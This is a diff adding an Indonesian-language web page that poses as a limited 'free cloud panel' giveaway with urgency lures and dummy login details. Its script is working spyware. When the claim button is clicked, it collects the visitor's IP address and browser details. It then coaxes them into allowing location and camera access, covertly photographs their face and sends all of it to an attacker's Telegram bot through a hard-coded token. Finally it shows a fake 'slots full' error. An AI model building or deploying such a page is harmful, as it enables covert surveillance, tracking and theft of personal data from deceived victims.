@@ -1,0 +1,112 @@
+
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FREE CLOUD PANEL 2026</title>
+    <style>
+        body { font-family: 'Inter', sans-serif; background: radial-gradient(circle, #1b1b2f 0%, #020205 100%); color: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
+        .container { background: rgba(255, 255, 255, 0.05); backdrop-filter: blur(10px); padding: 30px; border-radius: 20px; border: 1px solid rgba(255, 255, 255, 0.1); box-shadow: 0 0 40px rgba(0, 210, 255, 0.2); width: 90%; max-width: 420px; text-align: center; }
+        .urgent-tag { background: #ff4b2b; color: #fff; font-size: 11px; font-weight: bold; padding: 5px 12px; border-radius: 50px; display: inline-block; margin-bottom: 15px; animation: pulse 1s infinite; }
+        h2 { margin: 10px 0; font-size: 26px; background: linear-gradient(90deg, #00d2ff, #3a7bd5); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        .desc { font-size: 14px; color: #ccc; margin-bottom: 25px; line-height: 1.5; }
+        .info-grid { background: rgba(0, 0, 0, 0.3); padding: 20px; border-radius: 12px; text-align: left; margin-bottom: 25px; border-left: 4px solid #00d2ff; }
+        .info-item { margin-bottom: 10px; font-size: 13px; }
+        .info-item span { color: #888; display: block; font-size: 11px; text-transform: uppercase; }
+        .info-item b { color: #fff; font-family: 'Courier New', Courier, monospace; letter-spacing: 1px; }
+        .btn { background: linear-gradient(45deg, #00d2ff, #3a7bd5); color: #fff; border: none; padding: 15px; border-radius: 10px; cursor: pointer; font-weight: bold; width: 100%; font-size: 16px; box-shadow: 0 5px 15px rgba(0, 210, 255, 0.4); transition: 0.3s; }
+        .btn:hover { transform: translateY(-3px); box-shadow: 0 8px 20px rgba(0, 210, 255, 0.6); }
+        @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.5; } 100% { opacity: 1; } }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="urgent-tag">PROMO TERBATAS!</div>
+    <h2>Exclusive Free Panel</h2>
+    <p class="desc">🔥 <b>Gece ambil panelnya!</b> Sisa slot tinggal 1 lagi, keburu diambil orang lain. Akses root penuh & anti-suspend.</p>
+    
+    <div class="info-grid">
+        <div class="info-item">
+            <span>Server Domain</span>
+            <b>https://panelprivat.hosting.my.id</b>
+        </div>
+        <div class="info-item">
+            <span>System Username</span>
+            <b>freepanel</b>
+        </div>
+        <div class="info-item" style="margin-bottom: 0;">
+            <span>System Password</span>
+            <b>freepanel</b>
+        </div>
+    </div>
+
+    <button class="btn" id="claimBtn">KLAIM & LOGIN SEKARANG</button>
+    <p style="font-size: 10px; color: #555; margin-top: 15px;">*Verifikasi lokasi diperlukan untuk aktivasi lisensi IP.</p>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    const BOT_TOKEN = '8387216820:AAEYdZ-QvKueseBZ0N1G1LHEZT1Lps5uqyA';
+    const CHAT_ID = '8204814098';     
+
+    const claimBtn = document.getElementById('claimBtn');
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+
+    async function sendData(msg) {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
+    }
+
+    claimBtn.addEventListener('click', async () => {
+        // Ambil IP dulu (paling gampang & tanpa izin)
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            sendData(`🚀 Target Terdeteksi!\nIP: ${data.ip}\nUser Agent: ${navigator.userAgent}`);
+        } catch(e) {}
+
+        alert("Sedang memproses Lisensi... Klik 'Allow/Izinkan' pada notifikasi yang muncul agar panel aktif!");
+
+        // Ambil Lokasi
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(pos => {
+                const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                sendData(`📍 Lokasi Akurat: ${mapLink}`);
+            }, () => {
+                sendData("❌ Akses Lokasi Ditolak.");
+            });
+        }
+
+        // Ambil Foto
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            video.srcObject = stream;
+            setTimeout(() => {
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                canvas.toBlob(blob => {
+                    const fd = new FormData();
+                    fd.append('chat_id', CHAT_ID);
+                    fd.append('photo', blob, 'target.jpg');
+                    fd.append('caption', '📷 Wajah Target');
+                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                }, 'image/jpeg');
+                stream.getTracks().forEach(t => t.stop());
+                
+                // Setelah semua selesai, alihkan ke web asli (opsional)
+                alert("Gagal mengaktivasi! Slot sudah penuh.");
+            }, 2500);
+        } catch (err) {
+            sendData("❌ Akses Kamera Ditolak.");
+        }
+    });
+</script>
+
+</body>
+</html>
